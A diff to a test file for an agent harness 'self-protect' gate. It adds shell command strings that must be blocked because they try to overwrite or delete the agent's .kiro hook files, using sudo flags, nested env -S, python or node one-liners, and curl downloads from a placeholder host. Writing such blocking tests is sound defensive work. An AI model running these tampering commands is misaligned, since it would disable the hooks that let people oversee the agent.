@@ -443,6 +443,13 @@ test('self-protect allows mutating non-hook sibling paths under ~/.kiro while st
     'echo "open(\'.kiro/hooks/tg.json\',\'w\')" | python3.12 -W ignore',
     'echo "require(\'fs\').unlinkSync(\'.kiro/hooks/tg.json\')" | node -r fs',
     'env --debug curl -o .kiro/hooks/tg.json https://x',
+    'echo "open(\'.kiro/hooks/tg.json\',\'w\')" | python3.12 -W ignore # comment',
+    'echo "require(\'fs\')" | env -S "node -r fs" # .kiro/hooks/tg.json',
+    'sudo -D.kiro/hooks curl -o tg.json https://x',
+    'sudo -U root curl -o .kiro/hooks/tg.json https://x',
+    'sudo --chroot / curl -o .kiro/hooks/tg.json https://x',
+    'env -S "env -S \\"curl -o .kiro/hooks/tg.json https://x\\""',
+    'echo "open(\'.kiro/hooks/tg.json\',\'w\')" | python3 -m code',
   ]) {
     assert.match(gate.selfProtectReason('shell', { command: blocked }) || '', /self-protect-kiro-hooks/, `must block: ${blocked}`);
   }
